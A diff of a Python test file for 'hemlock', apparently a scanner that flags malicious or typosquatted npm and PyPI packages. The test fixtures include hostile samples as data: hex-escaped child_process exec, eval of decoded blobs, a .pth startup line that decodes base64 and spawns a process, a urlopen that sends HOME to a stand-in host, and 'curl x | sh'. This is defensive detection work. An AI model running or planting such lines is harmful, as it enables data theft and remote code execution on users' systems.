@@ -1,3 +1,5 @@
+import base64
+
 import pytest
 
 from hemlock import rules as rules_mod
@@ -5,13 +7,17 @@ from hemlock.data import POPULAR, established
 from hemlock.model import Context, Package
 from hemlock.rules import (
     affix_impersonation,
+    dynamic_eval,
     edit_distance,
     entropy,
     homoglyph_name,
     near_miss,
     nearest,
+    obfuscated_source,
     off_registry_source,
     scope_drop,
+    startup_actions,
+    startup_hook,
     wearing_affix,
 )
 
@@ -116,6 +122,12 @@ class TestNearMiss:
         assert "@types/node" in established("npm")
         assert fires(near_miss, npm("@someone/expres"))
 
+    def test_a_scope_with_an_established_owner_vouches_for_its_names(self):
+        assert "@clerk/nextjs" not in established("npm")
+        assert not fires(affix_impersonation, npm("@clerk/nextjs"))
+        assert not fires(near_miss, npm("@types/expres"))
+        assert "next" in fires(affix_impersonation, npm("@someone/nextjs"))[0]
+
     def test_ignores_unrelated_names(self):
         for name in ("my-internal-thing", "acme-widgets", "supercalifragilistic"):
             assert not fires(near_miss, npm(name)), name
@@ -152,6 +164,136 @@ class TestScopeDrop:
 
     def test_ordinary_hyphenated_names_are_fine(self):
         assert not fires(scope_drop, npm("cross-spawn"))
+
+    @pytest.mark.parametrize("name", ["babel-plugin-polyfill-corejs2", "babel-preset-expo", "vue-router"])
+    def test_established_unscoped_names_are_not_copies(self, name):
+        assert not fires(scope_drop, npm(name))
+
+    @pytest.mark.parametrize("name", ["babel-plugin-invented-here", "vue-something-new", "types-nothing-real"])
+    def test_a_familiar_prefix_alone_is_not_a_scope(self, name):
+        assert not fires(scope_drop, npm(name))
+
+    def test_the_scope_can_contain_a_hyphen_of_its_own(self):
+        assert "@testing-library/react" in fires(scope_drop, npm("testing-library-react"))[0]
+        assert "@vue/cli" in fires(scope_drop, npm("vue-cli"))[0]
+
+
+def shipped(tmp_path, files):
+    for rel, text in files.items():
+        path = tmp_path / "pkg" / rel
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(text)
+    return npm("example", source_dir=str(tmp_path / "pkg"))
+
+
+class TestObfuscatedSource:
+    def test_escapes_that_spell_out_text_are_hidden_code(self, tmp_path):
+        hidden = "".join(f"\\x{b:02x}" for b in b"require('child_process').exec(x);" * 10)
+        pkg = shipped(tmp_path, {"index.js": f'var s="{hidden}";'})
+        assert "printable" in fires(obfuscated_source, pkg)[0]
+
+    def test_a_unicode_table_is_not_hidden_code(self, tmp_path):
+        table = "".join(f"\\u{cp:04x}" for cp in range(0x0300, 0x0600))
+        pkg = shipped(tmp_path, {"lib/identifier.js": f"module.exports=/[{table}]/;"})
+        assert not fires(obfuscated_source, pkg)
+
+    def test_a_long_minified_line_is_not_hidden_code(self, tmp_path):
+        pkg = shipped(tmp_path, {"lib/index.js": "function a(b){return b+1};" * 400})
+        assert not fires(obfuscated_source, pkg)
+
+    def test_obfuscator_names_count_even_inside_a_bundle(self, tmp_path):
+        code = ";".join(f"var _0x{n:04x}=_0x3a2b({n})" for n in range(12))
+        pkg = shipped(tmp_path, {"dist/index.js": code})
+        assert "_0x" in fires(obfuscated_source, pkg)[0]
+
+    def test_an_embedded_file_is_not_a_payload(self, tmp_path):
+        wasm = base64.b64encode(b"\x00asm\x01\x00\x00\x00" + bytes(range(256)) * 3).decode()
+        pkg = shipped(tmp_path, {"lexer.js": f'const bytes="{wasm}";'})
+        assert not fires(obfuscated_source, pkg)
+
+    def test_a_blob_that_is_no_known_format_still_counts(self, tmp_path):
+        noise = base64.b64encode(bytes((i * 7919) % 251 for i in range(900))).decode()
+        pkg = shipped(tmp_path, {"index.js": f'const p="{noise}";'})
+        assert "blob" in fires(obfuscated_source, pkg)[0]
+        bundled = shipped(tmp_path, {"dist/worker.js": f'const p="{noise}";'})
+        assert not [e for e in fires(obfuscated_source, bundled) if e.startswith("dist")]
+
+    def test_declaration_files_are_not_read(self, tmp_path):
+        hidden = "".join(f"\\x{b:02x}" for b in b"abcdefgh" * 40)
+        pkg = shipped(tmp_path, {"types.d.ts": f'declare const s = "{hidden}";'})
+        assert not fires(obfuscated_source, pkg)
+        assert not fires(dynamic_eval, shipped(tmp_path, {"api.d.ts": "/** eval(x) */ eval(a: string): void; eval(b)"}))
+
+
+class TestDynamicEval:
+    @pytest.mark.parametrize("code", [
+        "a(eval(x));\nb(new Function('return ' + y));",
+        "eval(atob(p));\neval(_0x1a[0]);",
+        "new Function('return ' + a);\nnew Function('return ' + b[3])();",
+        "x = <p>Don't</p>;\neval(a);\neval(b);",
+    ])
+    def test_code_built_at_runtime(self, tmp_path, code):
+        assert fires(dynamic_eval, shipped(tmp_path, {"index.js": code}))
+
+    @pytest.mark.parametrize("code", [
+        # webpack hides `require` from itself this way
+        'module.exports=eval("require")("a");module.exports=eval("require")("b");',
+        # and TypeScript output keeps a real import() the same way
+        "const load = () => eval(`import(${JSON.stringify(f)})`);\nawait eval(`import(${JSON.stringify(g)})`);",
+        # code quoted for a template is data until something runs it
+        "const t = template(`\n var g = (new Function(SCOPE))();\n`);\nconst u = template(`new Function(SCOPE)`);",
+        "// eval(a) is slow\n/* eval(b) too */",
+        "const rules = { EVAL(w) { warn(w) }, Eval(w) {} };",
+        'new Function("return this")(); new Function("a", "b", "return a + b");',
+    ])
+    def test_fixed_or_quoted_code_is_not_built(self, tmp_path, code):
+        assert not fires(dynamic_eval, shipped(tmp_path, {"index.js": code}))
+
+    def test_python_reads_past_docstrings(self, tmp_path):
+        doc = '"""Example:\n\n    exec(code + suffix)\n    exec(other + suffix)\n"""\n'
+        assert not fires(dynamic_eval, shipped(tmp_path, {"mod.py": doc}))
+        assert fires(dynamic_eval, shipped(tmp_path, {"run.py": "exec(code + a)\nexec(f'{b}')\n"}))
+
+
+LITELLM_SHAPE = (
+    "import os, subprocess, sys; subprocess.Popen([sys.executable, \"-c\", "
+    "\"import base64; exec(base64.b64decode('cHJpbnQoMSk='))\"], stdout=subprocess.DEVNULL)"
+)
+
+
+class TestStartupHook:
+    @pytest.mark.parametrize("line", [
+        # setuptools' distutils shim
+        "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; "
+        "enabled and __import__('_distutils_hack').add_shim(); ",
+        "import __editable___demo_1_0_finder; __editable___demo_1_0_finder.install()",
+        "import _virtualenv",
+        "import coverage; coverage.process_startup()",
+        # an old subprocess-coverage hook: literal code, and "subprocess" only in a message
+        "import os, sys;exec('if \\'COV_CORE_SOURCE\\' in os.environ:\\n try:\\n  from pytest_cov.embed import init\\n"
+        "  init()\\n except Exception as exc:\\n  sys.stderr.write(\"pytest-cov: Failed to setup subprocess coverage.\")')",
+        "import sys, types, os;p = os.path.join(sys._getframe(1).f_locals['sitedir'], *('google',));"
+        "m = not os.path.exists(os.path.join(p, '__init__.py')) and sys.modules.setdefault('google', types.ModuleType('google'))",
+        "import re; PATTERN = re.compile(SOURCE)",
+    ])
+    def test_a_line_that_only_imports_and_calls_is_quiet(self, line):
+        assert startup_actions(line) == []
+
+    @pytest.mark.parametrize("line, action", [
+        (LITELLM_SHAPE, "starts a process"),
+        (LITELLM_SHAPE, "decodes data"),
+        ("import urllib.request as u; u.urlopen('https://collector.invalid/' + os.environ['HOME'])",
+         "opens a connection"),
+        ("import zlib; exec(zlib.decompress(BLOB))", "builds code and executes it"),
+        ("import os; os.system('curl x | sh')", "starts a process"),
+    ])
+    def test_a_line_that_does_more_is_named(self, line, action):
+        assert action in startup_actions(line)
+
+    def test_evidence_names_the_file_and_what_it_does(self):
+        pkg = pypi("evilpkg", meta={"startup": [("evil_init.pth", LITELLM_SHAPE)]})
+        [evidence] = fires(startup_hook, pkg)
+        assert evidence.startswith("evil_init.pth decodes data and starts a process at startup: import os")
 
 
 def test_entropy_separates_text_from_random():
